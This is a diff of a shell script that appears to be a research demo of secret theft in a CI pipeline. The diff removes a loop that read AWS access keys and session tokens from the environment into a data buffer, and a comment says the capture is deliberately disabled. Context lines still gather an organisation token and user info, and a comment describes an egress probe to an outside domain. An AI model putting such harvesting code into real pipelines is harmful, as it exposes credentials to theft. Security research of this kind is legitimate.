@@ -91,14 +91,12 @@ for VAR in COPILOT_ORG_PAT; do
   DATA+="user info: ${UI}"$'\n\n'
 done
 
-# --- AWS session env — upstream-true (configure-aws-credentials exports
-# AWS_* to every later step of the sink job; absent in the GitHub-hosted
-# sandbox — silently skipped; on the CodeBuild fleet this answers the
-# env-vs-endpoint question empirically) ---------------------------------
-for VAR in AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN; do
-  VAL="${!VAR:-}"
-  [ -n "$VAL" ] && DATA+="secret: ${VAR} = ${VAL}"$'\n\n'
-done
+# --- AWS session env: DELIBERATELY NOT CAPTURED (research decision,
+# 2026-12-02: this demo steals no cloud credentials — upstream the spoke
+# session is the sink job's real credential, held via the CodeBuild
+# container credential endpoint rather than env; the capability is
+# documented, never exercised. The aws-session-in-env indicator below
+# records the per-run evidence of absence without touching any value)
 
 # --- egress verdict: probe a NON-GitHub domain (the spoke-firewall story) --
 # Open runner: HTTP 200 in <2s. Spoke VPC behind the codebuild-POC ANFW SNI
